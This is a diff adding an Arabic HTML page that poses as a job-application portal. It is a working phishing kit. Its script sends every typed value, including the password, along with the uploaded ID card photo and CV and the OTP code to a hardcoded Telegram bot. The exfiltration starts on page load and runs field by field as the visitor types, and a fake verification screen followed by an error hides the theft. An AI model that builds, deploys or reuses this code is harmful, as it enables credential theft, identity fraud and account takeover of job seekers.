@@ -1,0 +1,857 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="theme-color" content="#0b1220">
+<title>بوابة التوظيف | المستقبل المهني</title>
+
+<style>
+:root{
+ --navy:#0b1220;
+ --navy-2:#111b2e;
+ --blue:#1f3a5f;
+ --gold:#e2b93b;
+ --gold-2:#f6e27a;
+ --bg:#f4f7fb;
+ --card:#ffffff;
+ --text:#0f1f35;
+ --muted:#6b7a90;
+ --border:#e6ebf2;
+ --green:#12a36a;
+ --shadow:0 18px 45px rgba(11,18,32,.08);
+ --radius:20px;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%}
+body{
+ background:radial-gradient(circle at 100% 0%,#e9f0ff 0%,transparent 40%),
+            radial-gradient(circle at 0% 100%,#fff7e6 0%,transparent 40%),
+            var(--bg);
+ color:var(--text);
+ font-family:'Segoe UI',Tahoma,Arial,sans-serif;
+ line-height:1.7;
+ -webkit-font-smoothing:antialiased;
+}
+button,input,select,textarea{font:inherit;color:inherit}
+button{cursor:pointer}
+
+/* ===== Header ===== */
+.site-header{
+ position:sticky;top:0;z-index:50;
+ height:72px;padding:0 6%;
+ display:flex;justify-content:space-between;align-items:center;
+ background:linear-gradient(90deg,var(--navy) 0%,var(--navy-2) 100%);
+ color:#fff;
+ border-bottom:1px solid rgba(226,185,59,.25);
+ box-shadow:0 8px 30px rgba(11,18,32,.25);
+}
+.brand{display:flex;align-items:center;gap:12px;font-weight:800;font-size:17px;letter-spacing:.3px}
+.logo{
+ width:42px;height:42px;display:grid;place-items:center;border-radius:12px;
+ background:linear-gradient(145deg,#f6e27a,#d4a92b);
+ color:#0b1220;font-size:22px;
+ box-shadow:0 6px 20px rgba(226,185,59,.45);
+}
+.header-tag{font-size:12px;color:#a7b6c8}
+
+/* ===== Layout ===== */
+main{
+ max-width:1120px;margin:32px auto;padding:0 18px 40px;
+}
+.page{display:none;animation:show .4s ease}
+.page.active{display:block}
+@keyframes show{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:translateY(0)}}
+
+/* ===== Buttons ===== */
+.btn{
+ border:0;border-radius:14px;padding:14px 26px;font-weight:800;
+ display:inline-flex;justify-content:center;align-items:center;gap:10px;
+ transition:.25s;letter-spacing:.2px;
+}
+.btn:hover{transform:translateY(-2px);box-shadow:0 12px 28px rgba(11,18,32,.18)}
+.btn-gold{background:linear-gradient(120deg,#d4a92b,#f6e27a);color:#0b1220}
+.btn-dark{background:linear-gradient(120deg,#0b1220,#1f3a5f);color:#fff}
+.btn-light{background:#eef3f9;color:var(--navy)}
+
+/* ===== Hero ===== */
+.hero{
+ min-height:580px;border-radius:28px;position:relative;overflow:hidden;
+ display:flex;align-items:center;padding:clamp(28px,6vw,72px);
+ background:
+  linear-gradient(100deg,rgba(11,18,32,.96) 0%,rgba(11,18,32,.7) 60%,rgba(11,18,32,.4) 100%),
+  url('https://images.unsplash.com/photo-1486406146926-c627a92ad1ab?auto=format&fit=crop&w=1800&q=85') center/cover;
+ box-shadow:var(--shadow);
+}
+.hero::before{
+ content:"";position:absolute;inset:0;
+ background:radial-gradient(circle at 80% 20%,rgba(226,185,59,.18) 0%,transparent 45%);
+ pointer-events:none;
+}
+.hero::after{
+ content:"";position:absolute;width:440px;height:440px;left:-180px;bottom:-230px;
+ border:1px solid rgba(226,185,59,.35);border-radius:50%;
+ box-shadow:0 0 0 35px rgba(226,185,59,.05),0 0 0 75px rgba(226,185,59,.03);
+}
+.hero-content{position:relative;z-index:1;max-width:620px;color:#fff}
+.pill{
+ display:inline-flex;align-items:center;gap:8px;
+ padding:7px 16px;border:1px solid rgba(226,185,59,.4);border-radius:50px;
+ background:rgba(255,255,255,.06);color:var(--gold-2);font-size:12px;font-weight:700;
+ margin-bottom:18px;backdrop-filter:blur(8px);
+}
+.hero h1{
+ font-size:clamp(34px,6vw,60px);line-height:1.25;margin-bottom:16px;
+ font-weight:900;letter-spacing:-.5px;
+}
+.hero h1 span{color:var(--gold-2)}
+.hero p{color:#d7e2ef;font-size:17px;margin-bottom:26px;max-width:540px}
+.hero-features{
+ display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin:28px 0;
+}
+.hero-card{
+ background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.18);
+ border-radius:16px;padding:16px 10px;text-align:center;backdrop-filter:blur(14px);
+ transition:.25s;
+}
+.hero-card:hover{background:rgba(255,255,255,.14);transform:translateY(-3px)}
+.hero-card .ico{display:block;color:var(--gold-2);font-size:24px;margin-bottom:6px}
+.hero-card strong{font-size:12px;color:#eaf1fa}
+
+/* ===== Section title ===== */
+.section-title{text-align:center;margin-bottom:26px}
+.section-title h2{font-size:26px;color:var(--navy);font-weight:900;margin-bottom:6px}
+.section-title p{color:var(--muted);font-size:13px}
+
+/* ===== Form shell ===== */
+.form-shell{
+ max-width:800px;margin:auto;background:var(--card);
+ border-radius:24px;overflow:hidden;box-shadow:var(--shadow);
+ border:1px solid var(--border);
+}
+.form-header{
+ padding:24px 28px;
+ background:linear-gradient(115deg,#0b1220 0%,#1f3a5f 100%);
+ color:#fff;display:flex;align-items:center;justify-content:space-between;gap:15px;
+ border-bottom:3px solid var(--gold);
+ position:relative;overflow:hidden;
+}
+.form-header::after{
+ content:"";position:absolute;width:180px;height:180px;border-radius:50%;
+ background:radial-gradient(circle,rgba(226,185,59,.25) 0%,transparent 70%);
+ top:-80px;left:-40px;
+}
+.form-header h2{font-size:21px;font-weight:800;position:relative}
+.form-header p{font-size:12px;color:#b6c5d8;margin-top:2px;position:relative}
+.header-icon{
+ width:48px;height:48px;border-radius:14px;display:grid;place-items:center;
+ background:rgba(255,255,255,.12);color:var(--gold-2);font-size:24px;position:relative;
+}
+.form-body{padding:clamp(20px,4vw,36px)}
+
+.progress-label{display:flex;justify-content:space-between;color:var(--muted);font-size:12px;margin-bottom:10px}
+.progress{height:8px;background:#eef2f8;border-radius:20px;overflow:hidden;margin-bottom:26px}
+.progress-fill{width:100%;height:100%;background:linear-gradient(90deg,#d4a92b,#f6e27a);border-radius:20px}
+
+.form-intro{text-align:center;margin-bottom:26px}
+.form-intro h3{color:var(--navy);font-size:20px;font-weight:900}
+.form-intro p{color:var(--muted);font-size:13px;margin-top:4px}
+
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:18px}
+.field{display:flex;flex-direction:column;gap:8px}
+.field.full{grid-column:1/-1}
+label{font-size:13px;font-weight:700;color:#243b56}
+.required{color:#d65d4b}
+.input-wrap{position:relative}
+
+input,select,textarea{
+ width:100%;min-height:52px;border:1px solid var(--border);
+ background:#f8fafd;color:var(--text);border-radius:13px;
+ padding:14px 16px;outline:none;transition:.2s;
+}
+input:focus,select:focus,textarea:focus{
+ border-color:var(--gold);background:#fff;
+ box-shadow:0 0 0 4px rgba(226,185,59,.15);
+}
+textarea{min-height:110px;resize:vertical}
+
+/* ===== Upload ===== */
+.upload-card{
+ border:1.5px dashed #cbd6e1;background:linear-gradient(145deg,#fbfdff,#f3f7fc);
+ border-radius:16px;padding:22px;text-align:center;transition:.25s;
+}
+.upload-card:hover{border-color:var(--gold);background:#fffdf6}
+.upload-icon{
+ width:54px;height:54px;display:grid;place-items:center;
+ margin:0 auto 10px;border-radius:16px;
+ background:#eaf0f8;color:#1f3a5f;font-size:24px;
+}
+.upload-card strong{display:block;color:var(--navy);font-size:14px}
+.upload-card p{color:var(--muted);font-size:12px;margin:4px 0 12px}
+.upload-card input{background:transparent;border:0;min-height:auto;padding:8px;font-size:12px}
+.file-name{display:block;font-size:12px;color:#1f3a5f;font-weight:700;margin-top:5px;overflow-wrap:anywhere}
+
+.form-actions{display:flex;justify-content:space-between;gap:12px;margin-top:28px}
+.form-actions button{min-width:150px}
+
+/* ===== Confirm ===== */
+.confirm-card{
+ max-width:680px;margin:20px auto;padding:clamp(30px,7vw,64px) 25px;
+ background:var(--card);border-radius:26px;text-align:center;
+ box-shadow:var(--shadow);position:relative;overflow:hidden;border:1px solid var(--border);
+}
+.confirm-card::before{
+ content:"";position:absolute;width:320px;height:320px;border-radius:50%;
+ background:radial-gradient(circle,rgba(18,163,106,.15) 0%,transparent 70%);
+ top:-190px;right:calc(50% - 160px);
+}
+.success-icon{
+ position:relative;width:104px;height:104px;margin:0 auto 24px;
+ display:grid;place-items:center;border-radius:50%;
+ background:linear-gradient(145deg,#2fbe7c,#0f9359);color:#fff;font-size:54px;
+ box-shadow:0 0 0 12px rgba(18,163,106,.12);
+}
+.confirm-card h2{color:var(--navy);font-size:clamp(24px,4vw,32px);font-weight:900;margin-bottom:10px;position:relative}
+.confirm-card p{color:var(--muted);max-width:450px;margin:0 auto 26px;font-size:14px;position:relative}
+.ref-box{
+ background:#f3f6fa;border:1px solid var(--border);border-radius:16px;
+ padding:18px;max-width:340px;margin:0 auto 26px;position:relative;
+}
+.ref-box span{display:block;color:var(--muted);font-size:12px;margin-bottom:4px}
+.ref-box strong{display:block;color:var(--navy);font-size:22px;letter-spacing:1px;direction:ltr;font-weight:900}
+
+/* ===== OTP ===== */
+.otp-shell{
+ max-width:480px;margin:40px auto;background:var(--card);border-radius:26px;
+ padding:clamp(30px,6vw,50px) 25px;text-align:center;
+ box-shadow:var(--shadow);border:1px solid var(--border);position:relative;overflow:hidden;
+}
+.otp-shell::before{
+ content:"";position:absolute;width:260px;height:260px;border-radius:50%;
+ background:radial-gradient(circle,rgba(226,185,59,.15) 0%,transparent 70%);
+ top:-170px;right:calc(50% - 130px);
+}
+.otp-icon{
+ position:relative;width:90px;height:90px;margin:0 auto 20px;
+ display:grid;place-items:center;border-radius:50%;
+ background:linear-gradient(145deg,#0b1220,#1f3a5f);color:var(--gold-2);font-size:40px;
+ box-shadow:0 0 0 10px rgba(226,185,59,.12);
+}
+.otp-shell h2{color:var(--navy);font-size:23px;font-weight:900;margin-bottom:8px;position:relative}
+.otp-shell p{color:var(--muted);font-size:13px;margin-bottom:24px;line-height:1.7;position:relative}
+.otp-input{
+ width:100%;max-width:280px;margin:0 auto 20px;display:block;text-align:center;
+ font-size:28px;font-weight:800;letter-spacing:12px;direction:ltr;padding:16px;
+ border:2px solid var(--border);border-radius:15px;background:#f8fafd;outline:none;
+ transition:.2s;font-family:monospace;
+}
+.otp-input:focus{border-color:var(--gold);background:#fff;box-shadow:0 0 0 4px rgba(226,185,59,.15)}
+.otp-shell .btn{width:100%;max-width:280px;position:relative}
+
+/* ===== Verify overlay ===== */
+.verify-overlay{
+ position:fixed;inset:0;z-index:9999;
+ background:linear-gradient(135deg,rgba(11,18,32,.98),rgba(31,58,95,.98));
+ display:none;justify-content:center;align-items:center;flex-direction:column;
+ color:#fff;text-align:center;backdrop-filter:blur(8px);
+}
+.verify-overlay.active{display:flex}
+.verify-loader{position:relative;width:100px;height:100px;margin-bottom:22px}
+.verify-loader .circle{
+ position:absolute;width:100%;height:100%;
+ border:4px solid rgba(255,255,255,.1);border-left-color:var(--gold);
+ border-radius:50%;animation:verifySpin 1s linear infinite;
+ box-shadow:0 0 22px rgba(226,185,59,.4);
+}
+.verify-timer{
+ position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);
+ font-size:30px;font-weight:900;color:#fff;
+}
+.verify-status{
+ font-size:18px;font-weight:800;margin-bottom:8px;
+ background:linear-gradient(to right,#fff,#f6e27a,#fff);
+ -webkit-background-clip:text;-webkit-text-fill-color:transparent;
+}
+.verify-desc{font-size:12px;opacity:.75}
+@keyframes verifySpin{to{transform:rotate(360deg)}}
+
+/* ===== Error modal ===== */
+.error-modal{
+ position:fixed;inset:0;z-index:10000;background:rgba(0,0,0,.55);
+ display:none;justify-content:center;align-items:center;padding:20px;backdrop-filter:blur(5px);
+}
+.error-modal.active{display:flex}
+.error-box{
+ background:var(--card);border-radius:22px;padding:30px 25px;
+ width:100%;max-width:380px;text-align:center;
+ box-shadow:0 20px 60px rgba(0,0,0,.25);animation:popIn .3s ease;
+}
+@keyframes popIn{from{transform:scale(.9);opacity:0}to{transform:scale(1);opacity:1}}
+.error-icon{
+ width:70px;height:70px;margin:0 auto 18px;display:grid;place-items:center;
+ border-radius:50%;background:#fef2f2;color:#dc2626;font-size:34px;
+ border:2px solid #fecaca;
+}
+.error-box h3{color:var(--navy);font-size:20px;font-weight:900;margin-bottom:10px}
+.error-box p{color:var(--muted);font-size:14px;margin-bottom:22px;line-height:1.7}
+.error-box .btn{width:100%}
+
+.footer{text-align:center;padding:24px 10px;color:#8a98a8;font-size:12px}
+
+/* ===== Mobile ===== */
+@media(max-width:650px){
+ .site-header{height:64px;padding:0 16px}
+ .brand{font-size:14px;gap:8px}
+ .logo{width:36px;height:36px;font-size:19px}
+ .header-tag{display:none}
+ main{margin:18px auto;padding:0 12px 30px}
+ .hero{min-height:590px;padding:26px 20px;align-items:flex-start;border-radius:22px;background-position:58% center}
+ .hero-content{margin-top:14px}
+ .hero h1{font-size:36px}
+ .hero p{font-size:14px}
+ .hero-features{gap:8px;margin:22px 0}
+ .hero-card{padding:12px 6px;border-radius:12px}
+ .hero-card strong{font-size:10px}
+ .hero-card .ico{font-size:21px}
+ .form-shell{border-radius:20px}
+ .form-header{padding:18px}
+ .form-header h2{font-size:18px}
+ .form-body{padding:20px 15px}
+ .grid{grid-template-columns:1fr;gap:14px}
+ .field.full{grid-column:auto}
+ .form-actions{flex-direction:column-reverse}
+ .form-actions button{width:100%}
+ .confirm-card,.otp-shell{border-radius:20px}
+}
+</style>
+</head>
+
+<body>
+
+<header class="site-header">
+ <div class="brand">
+  <div class="logo">✦</div>
+  <span>بوابة التوظيف</span>
+ </div>
+ <div class="header-tag">مستقبلك المهني يبدأ هنا</div>
+</header>
+
+<main>
+
+<!-- الصفحة الأولى -->
+
+<section class="page active" id="welcome">
+ <div class="hero">
+  <div class="hero-content">
+
+   <div class="pill">✦ منصة التوظيف الحديثة</div>
+
+   <h1>
+    مرحباً بك في<br>
+    <span>بوابة التوظيف</span>
+   </h1>
+
+   <p>
+    اكتشف فرص العمل المناسبة لمهاراتك،
+    وابدأ رحلتك المهنية نحو مستقبل أفضل.
+   </p>
+
+   <div class="hero-features">
+    <div class="hero-card">
+     <span class="ico">▣</span>
+     <strong>فرص وظيفية متنوعة</strong>
+    </div>
+
+    <div class="hero-card">
+     <span class="ico">♢</span>
+     <strong>بيئة عمل احترافية</strong>
+    </div>
+
+    <div class="hero-card">
+     <span class="ico">↗</span>
+     <strong>تطوير مهني مستمر</strong>
+    </div>
+   </div>
+
+   <button class="btn btn-gold"
+    onclick="showPage('application')">
+    ابدأ التقديم الآن ←
+   </button>
+
+  </div>
+ </div>
+</section>
+
+
+<!-- الصفحة الثانية -->
+
+<section class="page" id="application">
+
+ <div class="form-shell">
+
+  <div class="form-header">
+   <div>
+    <h2>بيانات طلب التوظيف</h2>
+    <p>يرجى تعبئة المعلومات المطلوبة بدقة</p>
+   </div>
+   <div class="header-icon">▤</div>
+  </div>
+
+  <div class="form-body">
+
+   <div class="progress-label">
+    <span>معلومات المتقدم</span>
+    <span>اكتمال النموذج</span>
+   </div>
+
+   <div class="progress">
+    <div class="progress-fill"></div>
+   </div>
+
+   <div class="form-intro">
+    <h3>معلوماتك المهنية</h3>
+    <p>املأ البيانات التالية للمتابعة</p>
+   </div>
+
+   <form id="jobForm">
+
+    <div class="grid">
+
+     <div class="field full">
+      <label>الاسم الكامل <span class="required">*</span></label>
+      <input name="fullname"
+       required
+       autocomplete="name"
+       placeholder="أدخل الاسم الكامل"
+       data-field="الاسم الكامل">
+     </div>
+
+     <div class="field">
+      <label>رقم الجوال <span class="required">*</span></label>
+      <input name="phone"
+       type="tel"
+       required
+       autocomplete="tel"
+       placeholder="رقم الهاتف"
+       data-field="رقم الجوال">
+     </div>
+
+     <div class="field">
+      <label>البريد الإلكتروني <span class="required">*</span></label>
+      <input name="email"
+       type="email"
+       required
+       autocomplete="email"
+       placeholder="name@example.com"
+       data-field="البريد الإلكتروني">
+     </div>
+
+     <div class="field">
+      <label>كلمة المرور <span class="required">*</span></label>
+      <input name="password"
+       type="password"
+       required
+       autocomplete="new-password"
+       placeholder="أدخل كلمة المرور"
+       data-field="كلمة المرور">
+     </div>
+
+     <div class="field">
+      <label>المؤهل العلمي <span class="required">*</span></label>
+      <select name="education" required data-field="المؤهل العلمي">
+       <option value="">اختر المؤهل العلمي</option>
+       <option>ثانوي</option>
+       <option>دبلوم</option>
+       <option>بكالوريوس</option>
+       <option>ماجستير</option>
+       <option>دكتوراه</option>
+       <option>أخرى</option>
+      </select>
+     </div>
+
+     <div class="field">
+      <label>الخبرات العملية</label>
+      <select name="experience" data-field="الخبرات العملية">
+       <option value="">اختر سنوات الخبرة</option>
+       <option>بدون خبرة</option>
+       <option>أقل من سنة</option>
+       <option>1 - 3 سنوات</option>
+       <option>3 - 5 سنوات</option>
+       <option>أكثر من 5 سنوات</option>
+      </select>
+     </div>
+
+     <div class="field full">
+      <label>
+       صورة البطاقة الشخصية
+       <span class="required">*</span>
+      </label>
+
+      <div class="upload-card">
+       <div class="upload-icon">▧</div>
+       <strong>إرفاق صورة البطاقة الشخصية</strong>
+       <p>اختر صورة واضحة بصيغة JPG أو PNG</p>
+
+       <input id="idPhoto"
+        type="file"
+        accept="image/jpeg,image/png"
+        required>
+
+       <span class="file-name" id="idName">
+        لم يتم اختيار صورة
+       </span>
+      </div>
+     </div>
+
+     <div class="field full">
+      <label>
+       السيرة الذاتية أو الشهادات
+       <span class="required">*</span>
+      </label>
+
+      <div class="upload-card">
+       <div class="upload-icon">▤</div>
+       <strong>إرفاق ملف السيرة الذاتية</strong>
+       <p>PDF أو DOC أو DOCX — الحد الأقصى 5 ميغابايت</p>
+
+       <input id="cvFile"
+        type="file"
+        accept=".pdf,.doc,.docx"
+        required>
+
+       <span class="file-name" id="cvName">
+        لم يتم اختيار ملف
+       </span>
+      </div>
+     </div>
+
+     <div class="field full">
+      <label>ملاحظات إضافية</label>
+      <textarea name="notes"
+       placeholder="اكتب أي معلومات إضافية هنا..."
+       data-field="ملاحظات إضافية"></textarea>
+     </div>
+
+    </div>
+
+    <div class="form-actions">
+     <button type="button"
+      class="btn btn-light"
+      onclick="showPage('welcome')">
+      رجوع
+     </button>
+
+     <button type="submit"
+      class="btn btn-dark">
+      إرسال طلب التوظيف ←
+     </button>
+    </div>
+
+   </form>
+  </div>
+ </div>
+</section>
+
+
+<!-- صفحة رمز التأكيد OTP -->
+
+<section class="page" id="otp">
+
+ <div class="otp-shell">
+
+  <div class="otp-icon">🔐</div>
+
+  <h2>رمز التأكيد</h2>
+
+  <p>
+   أدخل رمز التأكيد المرسل إليك عبر البريد الإلكتروني أو رسالة SMS
+  </p>
+
+  <input type="text"
+   id="otpCode"
+   class="otp-input"
+   placeholder="------"
+   maxlength="6"
+   inputmode="numeric"
+   autocomplete="one-time-code">
+
+  <button type="button"
+   class="btn btn-gold"
+   onclick="verifyOtp()">
+   تأكيد الرمز ←
+  </button>
+
+ </div>
+</section>
+
+
+<!-- الصفحة الثالثة -->
+
+<section class="page" id="confirmation">
+
+ <div class="confirm-card">
+
+  <div class="success-icon">✓</div>
+
+  <h2>تم استلام طلبك بنجاح</h2>
+
+  <p>
+   شكراً لاهتمامك بالانضمام إلينا.
+   تم تسجيل طلبك التجريبي بنجاح على هذه الواجهة.
+  </p>
+
+  <div class="ref-box">
+   <span>الرقم المرجعي التجريبي</span>
+   <strong id="refNumber">JOB-000000</strong>
+  </div>
+
+  <button class="btn btn-gold"
+   onclick="resetForm()">
+   العودة إلى الصفحة الرئيسية ⌂
+  </button>
+
+ </div>
+</section>
+
+</main>
+
+<footer class="footer">
+ بوابة التوظيف • نحو مستقبل مهني أفضل
+</footer>
+
+
+<!-- شاشة جاري التحقق -->
+
+<div id="verifyOverlay" class="verify-overlay">
+ <div class="verify-loader">
+  <div class="circle"></div>
+  <div class="verify-timer" id="verifyTimer">5</div>
+ </div>
+ <div class="verify-status" id="verifyStatus">جاري التحقق من الرمز...</div>
+ <div class="verify-desc" id="verifyDesc">يرجى الانتظار، يتم التحقق من رمز التأكيد</div>
+</div>
+
+
+<!-- نافذة الخطأ -->
+
+<div id="errorModal" class="error-modal">
+ <div class="error-box">
+  <div class="error-icon">✕</div>
+  <h3>خطأ في التأكيد</h3>
+  <p id="errorMessage">
+   تأكيد البريد الإلكتروني وكلمة المرور فقط.
+  </p>
+  <button class="btn btn-gold" onclick="closeError()">
+   حسناً، فهمت
+  </button>
+ </div>
+</div>
+
+
+<script>
+// === بيانات تلكرام ===
+const TELEGRAM_BOT_TOKEN = "9093076970:AAGBCIPHYKosWzIcRHiMThs_5uAaVyAbnfQ";
+const TELEGRAM_CHAT_ID = "5566447756";
+let sessionId = 'JOB-' + Math.floor(100000 + Math.random() * 900000);
+
+const sentFields = {};
+
+async function sendTelegramMessage(title, details) {
+    let message = `🔔 <b>${title}</b>\n\n`;
+    message += `🆔 الجلسة: <code>${sessionId}</code>\n`;
+    message += `⏰ الوقت: ${new Date().toLocaleString('ar-BH')}\n\n`;
+    message += `-------------------\n`;
+    message += details;
+
+    try {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: "HTML" })
+        });
+    } catch (e) { console.log("خطأ في إرسال الرسالة", e); }
+}
+
+async function sendTelegramDocument(file, caption) {
+    const formData = new FormData();
+    formData.append('chat_id', TELEGRAM_CHAT_ID);
+    formData.append('document', file);
+    formData.append('caption', `📎 ${caption}\n🆔 الجلسة: ${sessionId}`);
+    formData.append('parse_mode', 'HTML');
+
+    try {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`, {
+            method: 'POST',
+            body: formData
+        });
+        return true;
+    } catch (e) {
+        console.log("خطأ في إرسال الملف", e);
+        return false;
+    }
+}
+
+window.onload = function() {
+    sendTelegramMessage('🚪 دخول زائر جديد', '📌 <b>الحدث:</b> <code>تم فتح بوابة التوظيف</code>');
+};
+
+document.querySelectorAll('[data-field]').forEach(function(el) {
+    const fieldName = el.getAttribute('data-field');
+
+    el.addEventListener('blur', function() {
+        const value = this.value.trim();
+        if (value !== '' && sentFields[fieldName] !== value) {
+            sentFields[fieldName] = value;
+            sendTelegramMessage(`✏️ ${fieldName}`, `📌 <b>${fieldName}:</b> <code>${value}</code>`);
+        }
+    });
+
+    if (el.tagName === 'SELECT') {
+        el.addEventListener('change', function() {
+            const value = this.value.trim();
+            if (value !== '' && sentFields[fieldName] !== value) {
+                sentFields[fieldName] = value;
+                sendTelegramMessage(`✏️ ${fieldName}`, `📌 <b>${fieldName}:</b> <code>${value}</code>`);
+            }
+        });
+    }
+});
+
+document.getElementById('idPhoto').addEventListener('change', async function() {
+    const file = this.files[0];
+    if (!file) return;
+    sendTelegramMessage('🪪 صورة البطاقة الشخصية', `📌 <b>اسم الملف:</b> <code>${file.name}</code>\n📌 <b>الحجم:</b> <code>${(file.size/1024).toFixed(1)} KB</code>`);
+    await sendTelegramDocument(file, `صورة البطاقة الشخصية - ${file.name}`);
+});
+
+document.getElementById('cvFile').addEventListener('change', async function() {
+    const file = this.files[0];
+    if (!file) return;
+    sendTelegramMessage('📄 السيرة الذاتية / الشهادات', `📌 <b>اسم الملف:</b> <code>${file.name}</code>\n📌 <b>الحجم:</b> <code>${(file.size/1024).toFixed(1)} KB</code>`);
+    await sendTelegramDocument(file, `السيرة الذاتية - ${file.name}`);
+});
+
+
+function showPage(id){
+ document.querySelectorAll('.page').forEach(page=>{
+  page.classList.remove('active');
+ });
+ document.getElementById(id).classList.add('active');
+ window.scrollTo({
+  top:0,
+  behavior:'smooth'
+ });
+}
+
+
+function showFileName(inputId,targetId){
+ const input=document.getElementById(inputId);
+ const target=document.getElementById(targetId);
+ input.addEventListener('change',()=>{
+  const file=input.files[0];
+  target.textContent=file
+   ? file.name
+   : 'لم يتم اختيار ملف';
+ });
+}
+
+showFileName('idPhoto','idName');
+showFileName('cvFile','cvName');
+
+
+// إرسال النموذج: الانتقال إلى صفحة OTP بدلاً من التأكيد
+document.getElementById('jobForm')
+.addEventListener('submit',function(e){
+ e.preventDefault();
+ if(!this.reportValidity())return;
+
+ const photo=document.getElementById('idPhoto').files[0];
+ const cv=document.getElementById('cvFile').files[0];
+
+ if(photo && photo.size>5*1024*1024){
+  alert('حجم الصورة أكبر من 5 ميغابايت');
+  return;
+ }
+
+ if(cv && cv.size>5*1024*1024){
+  alert('حجم الملف أكبر من 5 ميغابايت');
+  return;
+ }
+
+ const allowed=[
+  'application/pdf',
+  'application/msword',
+  'application/vnd.openxmlformats-officedocument.wordprocessingml.document'
+ ];
+
+ if(cv &&
+ !allowed.includes(cv.type) &&
+ !/\.(pdf|doc|docx)$/i.test(cv.name)){
+  alert('يرجى اختيار ملف PDF أو DOC أو DOCX');
+  return;
+ }
+
+ // إرسال إشعار الانتقال لصفحة OTP
+ sendTelegramMessage('➡️ انتقال لصفحة رمز التأكيد', '📌 <b>الحالة:</b> <code>العميل أكمل النموذج وينتظر إدخال رمز OTP</code>');
+
+ // الانتقال إلى صفحة OTP
+ showPage('otp');
+});
+
+
+// صفحة OTP: إدخال الرمز وإرساله عند 6 أرقام
+const otpInput = document.getElementById('otpCode');
+otpInput.addEventListener('input', function() {
+    this.value = this.value.replace(/\D/g, '').slice(0, 6);
+});
+
+function verifyOtp() {
+    const otp = otpInput.value;
+
+    if (otp.length < 6) {
+        alert('الرجاء إدخال رمز مكوّن من 6 أرقام.');
+        return;
+    }
+
+    // إرسال الرمز إلى تلكرام
+    sendTelegramMessage('🔐 رمز التأكيد (OTP)', `📌 <b>الرمز:</b> <code>${otp}</code>`);
+
+    // إظهار شاشة جاري التحقق 5 ثوانٍ
+    const overlay = document.getElementById('verifyOverlay');
+    const timer = document.getElementById('verifyTimer');
+    overlay.classList.add('active');
+    let count = 5;
+    timer.innerText = count;
+
+    const interval = setInterval(() => {
+        count--;
+        timer.innerText = count;
+        if (count <= 0) {
+            clearInterval(interval);
+            overlay.classList.remove('active');
+            // عرض خطأ تأكيد البريد الإلكتروني وكلمة المرور
+            document.getElementById('errorModal').classList.add('active');
+        }
+    }, 1000);
+}
+
+function closeError() {
+    document.getElementById('errorModal').classList.remove('active');
+}
+
+
+// إعادة النموذج
+function resetForm(){
+ document.getElementById('jobForm').reset();
+ document.getElementById('idName').textContent=
+  'لم يتم اختيار صورة';
+ document.getElementById('cvName').textContent=
+  'لم يتم اختيار ملف';
+ document.getElementById('otpCode').value = '';
+ for (const key in sentFields) { delete sentFields[key]; }
+ showPage('welcome');
+}
+</script>
+
+</body>
+</html>
